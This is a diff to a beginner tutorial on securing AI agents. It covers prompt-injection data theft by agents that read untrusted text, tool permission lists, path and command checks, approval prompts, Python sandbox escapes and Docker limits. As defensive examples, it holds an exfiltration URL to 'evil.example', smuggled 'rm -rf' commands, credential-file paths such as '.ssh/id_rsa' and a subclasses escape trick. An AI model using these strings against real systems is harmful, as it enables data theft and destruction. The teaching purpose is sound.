@@ -19,6 +19,8 @@ An agent can lose your data if it has these three things **together**:
 3. it can **send** something outside (email, web request, public comment)
 
 Take away one of the three, and this attack does not work any more.
+
+**Example: three things that are dangerous together**
 ```python
 tools = {
     "read_my_files": {"private"},
@@ -33,6 +35,15 @@ def dangerous(names):
 print(dangerous(["read_my_files", "send_email"]))
 print(dangerous(["read_my_files", "read_web_page", "send_email"]))
 ```
+```output
+False
+True
+```
+**Explanation:**
+- Each tool has a label: it reads private data, it reads unknown text, or it sends.
+- `set().union(*...)` puts all the labels together.
+- With two tools, one label is absent: False.
+- With the web page too, we have all three: True.
 Be careful: "read a web page" can also send! The address `https://evil.example/?d=SECRET` carries data out.
 #### Walls that do not depend on the model
 - **Separate agents:** the one that reads unknown texts has no dangerous tools. It returns only data in a fixed form (a number, a date, yes/no), not free text.
@@ -60,6 +71,11 @@ has = {"private", "unknown", "send"}
 for remove in sorted(has):
     # all three are needed for this attack, so one change stops it
     print("without", remove, "->", "still dangerous" if has - {remove} == {"private", "unknown", "send"} else "this attack is stopped")
+```
+```output
+without private -> this attack is stopped
+without send -> this attack is stopped
+without unknown -> this attack is stopped
 ```
 ### practice
 Write the class `Session`. `tools` is a dict name → `{"does": function, "kinds": set}`. The kinds are `private`, `unknown`, `send`.
@@ -148,18 +164,31 @@ Do not ask "is the model good?". Ask "what is it **able** to do?".
 **Permissions** are rules in your code: this tool is free, this one needs a person, this one is forbidden. Give the agent the smallest rights that are enough for the job.
 ### course
 #### Three levels
+**Example 1: what is not in the list is forbidden**
 ```python
 RULES = {"read_file": "allow", "write_file": "ask", "delete_file": "deny"}
 
 def decide(tool):
-    return RULES.get(tool, "deny")                            # unknown? no!
+    return RULES.get(tool, "deny")
 
 for tool in ("read_file", "write_file", "delete_file", "new_tool"):
     print(tool, "->", decide(tool))
 ```
+```output
+read_file -> allow
+write_file -> ask
+delete_file -> deny
+new_tool -> deny
+```
+**Explanation:**
+- `RULES.get(tool, "deny")` gives the rule, or `deny` if the tool is not there.
+- `new_tool` has no rule, so the answer is deny.
+- So if you forget a tool, nothing bad happens.
 The last line is the most important: what is not in the list is **forbidden**. The opposite (everything is free, except…) always forgets something.
 #### The arguments count too
 `read_file("src/a.py")` is harmless, `read_file("../../.ssh/id_rsa")` is not. So check the **path**, after you made it complete:
+
+**Example 2: stay inside the folder**
 ```python
 from pathlib import Path
 
@@ -168,6 +197,18 @@ for name in ("src/a.py", "../secret.txt", "/etc/passwd", "src/../../x", "src/../
     full = (root / name).resolve()
     print(f"{name:15} {'ok' if full.is_relative_to(root) else 'NO'}")
 ```
+```output
+src/a.py        ok
+../secret.txt   NO
+/etc/passwd     NO
+src/../../x     NO
+src/../b.py     ok
+```
+**Explanation:**
+- `root / name` joins the two paths. `resolve()` calculates the real path, without `..`.
+- `is_relative_to(root)` asks: is it still inside the project?
+- `src/../b.py` goes up and down, but it stays inside: ok.
+- `../secret.txt` goes out: NO.
 `resolve()` removes the `..` and follows the links. Do not compare texts: `/project-old/x` also starts with `/project`.
 #### Commands
 A list like "allow `git`" is not enough: `git push --force` is not `git status`. And `ls; rm -rf /` starts with `ls`. So:
@@ -217,6 +258,12 @@ def allowed(command):
 for c in ("git diff src", "git push", "pytest; rm -rf .", "pytestx"):
     # "pytest;" is another word than "pytest", so it is refused
     print(f"{c:20} {allowed(c)}")
+```
+```output
+git diff src         True
+git push             False
+pytest; rm -rf .     False
+pytestx              False
 ```
 ### practice
 1. `inside(root, name)`: return the full `Path` if `name` is inside `root` (or is `root`), else raise a `PermissionError`. An absolute path is good if it is inside.
@@ -314,6 +361,8 @@ If you ask for everything, the person clicks "yes" 50 times without reading. So 
 #### Show the exact action
 Bad: "The agent wants to use the tool email. OK?"
 Good:
+
+**Example 1: show the real action**
 ```python
 def show(tool, args):
     lines = [f"The agent wants to use: {tool}"]
@@ -322,9 +371,22 @@ def show(tool, args):
 
 print(show("send_email", {"to": "client@example.com", "subject": "Your order", "files": ["bill.pdf"]}))
 ```
+```output
+The agent wants to use: send_email
+  to: 'client@example.com'
+  subject: 'Your order'
+  files: ['bill.pdf']
+This cannot be undone. Yes or no?
+```
+**Explanation:**
+- `args.items()` gives each argument with its value, and we write one line for each.
+- `!r` shows the quotes, so a strange space is easy to see.
+- The person sees the address, the subject and the file before the yes.
 Do not show a summary **written by the model**: it can be wrong, or an attacker can write it. Your code shows the real arguments.
 #### The yes is for this action only
 Between the yes and the action, the arguments must not change. So save a **fingerprint** (hash) of the action with the yes, and compare it before you execute:
+
+**Example 2: a fingerprint of the action**
 ```python
 import hashlib, json
 
@@ -334,6 +396,14 @@ def fingerprint(tool, args):
 yes_for = fingerprint("pay", {"to": "Sara", "euros": 5})
 print(yes_for == fingerprint("pay", {"euros": 5, "to": "Sara"}), yes_for == fingerprint("pay", {"to": "Sara", "euros": 500}))
 ```
+```output
+True False
+```
+**Explanation:**
+- `json.dumps(..., sort_keys=True)` always writes the keys in the same order.
+- `sha256` makes a short code from this text. We keep 12 characters.
+- The same arguments in another order give the same code: True.
+- 500 euros in place of 5 gives another code: False. So the old yes is not good for it.
 #### No answer is a no
 If nobody answers, do nothing. The agent must be able to **wait**: save its state, and continue tomorrow when the yes arrives. And tell the model the reason of a no, so it can find another way.
 ### solved
@@ -371,6 +441,9 @@ def execute(action):
 
 # the second time it must ask again
 print(execute("delete old.txt"), "/", execute("delete old.txt"))
+```
+```output
+done / ask again
 ```
 ### practice
 Write the class `Approvals`. The time is a number of seconds, given by a function `clock()`.
@@ -457,6 +530,8 @@ A **sandbox** is a closed place where the code can break only the sandbox.
 ### course
 #### Python alone is not a sandbox
 An idea: give the code a small list of functions. It does not work:
+
+**Example: a small list does not protect**
 ```python
 safe = {"__builtins__": {"print": print, "len": len}}
 try:
@@ -464,8 +539,17 @@ try:
 except NameError as e:
     print("blocked:", e)
 
-exec("print(len(().__class__.__base__.__subclasses__()))", safe)    # and this?
+exec("print(len(().__class__.__base__.__subclasses__()))", safe)
 ```
+```output
+blocked: name 'open' is not defined
+1107
+```
+**Explanation:**
+- `exec` runs a text as code. We give it only `print` and `len`.
+- `open` is not in the list, so the first line is blocked.
+- The second line starts from `()` and goes to its class, and then to all the classes of Python. It counts them.
+- So the code can go around the list.
 The second line used only `()`, and it reached **all** the classes of the program. From there, people know ways to open files. In Python, everything is connected. So the wall must be **outside** of Python.
 #### The levels
 | Level | Protects against |
@@ -517,6 +601,13 @@ bad_check = lambda source: "import os" not in source
 for source in ("import os", "import  os", "from os import system", "__import__('o' + 's')", "open('/etc/passwd')"):
     # only the first one is refused, so a list of bad words is not a sandbox
     print(f"{source:25} {'accepted' if bad_check(source) else 'refused'}")
+```
+```output
+import os                 refused
+import  os                accepted
+from os import system     accepted
+__import__('o' + 's')     accepted
+open('/etc/passwd')       accepted
 ```
 ### practice
 An **alarm** (not a wall!) is still useful: it shows a person what to look at.
@@ -613,12 +704,21 @@ docker run --rm \
 No. All the containers use the **same kernel** of the system. An error in the kernel can open the cage. For code from unknown people, use a stronger wall (gVisor, a virtual machine). For your own agent, a container with these settings is a good level.
 #### Time
 `docker run` has no option for a time limit. Set the limit in your program, and then stop the container **by its name**: if you only stop the command `docker`, the container can continue.
+
+**Example: the plan to stop a container**
 ```python
 def stop_plan(name, seconds):
     return [f"wait at most {seconds} s for the result", f"if it is too late: docker kill {name}"]
 
 print(stop_plan("task-42", 10))
 ```
+```output
+['wait at most 10 s for the result', 'if it is too late: docker kill task-42']
+```
+**Explanation:**
+- The function only writes the two steps as texts.
+- First we wait for the result, but not more than 10 seconds.
+- Then `docker kill` stops the container by its name.
 #### Prepare the image before
 Without a network, `pip install` does not work inside. So put the libraries in the image when you build it (`Dockerfile`), and then run without the network.
 ### solved
@@ -647,6 +747,10 @@ needed = ["--network", "--read-only", "--pids-limit", "--user", "--cap-drop"]
 print("absent:", [n for n in needed if n not in command])
 # a key is visible inside the container
 print("secrets:", [w for w in command if "KEY" in w])
+```
+```output
+absent: ['--network', '--read-only', '--pids-limit', '--user', '--cap-drop']
+secrets: ['OPENAI_KEY=abc']
 ```
 ### practice
 1. `docker_command(name, image, folder, program, memory="256m", write=False)`: return the **list** of words, in this order: `docker run --rm --name NAME --network none --read-only --tmpfs /tmp:size=64m --memory MEMORY --cpus 1 --pids-limit 64 --cap-drop ALL --security-opt no-new-privileges --user 1000:1000 -v FOLDER:/work:ro -w /work IMAGE PROGRAM…`. `program` is a list. With `write=True`, the volume has no `:ro`. Raise a `ValueError` if `folder` is not absolute, is `/`, or contains `:`, or if `name` has other characters than letters, digits, `_`, `-`.
@@ -743,10 +847,12 @@ So each run needs limits: **time**, **memory**, and the **size of the output**.
 ### course
 #### Time
 On your computer, `subprocess.run(..., timeout=10)` raises `TimeoutExpired`. The page cannot start processes, but we can count the lines that Python executes:
+
+**Example: stop code that never ends**
 ```python
 import sys
 
-class TooLong(BaseException):                                  # not Exception: the code must not catch it easily
+class TooLong(BaseException):
     pass
 
 def limited(function, max_lines):
@@ -774,6 +880,16 @@ try:
 except TooLong as e:
     print("stopped:", e)
 ```
+```output
+45
+stopped: more than 1000 lines
+```
+**Explanation:**
+- `sys.settrace(watch)` calls `watch` for each line that Python executes.
+- We count the lines. Over 1000, we raise `TooLong`.
+- The sum from 0 to 9 is short, so it gives 45.
+- `endless` never stops alone, so our limit stops it.
+- `finally` always takes the watcher away, also after an error.
 This is good for learning. For real protection, use a process: the code cannot stop its own judge.
 #### Memory
 On Linux, a process can have a limit. In Docker, `--memory 256m` does it. When it is too much, the system **kills** the process:
@@ -813,6 +929,15 @@ lines = [f"line {i}" for i in range(1, 10_000)] + ["ValueError: bad price"]
 head, tail = 2, 4
 # the start, how many lines are removed, and the end
 print("\n".join(lines[:head] + [f"[{len(lines) - head - tail} lines removed]"] + lines[-tail:]))
+```
+```output
+line 1
+line 2
+[9994 lines removed]
+line 9997
+line 9998
+line 9999
+ValueError: bad price
 ```
 ### practice
 1. `limited(function, max_lines)`: run `function()` with the line counter. Return `("ok", result)`, `("error", "ValueError: text")` or `("time", None)`. The trace is always removed at the end (the old one comes back: `sys.gettrace()`), also after an error. The code must not escape with `except Exception`.
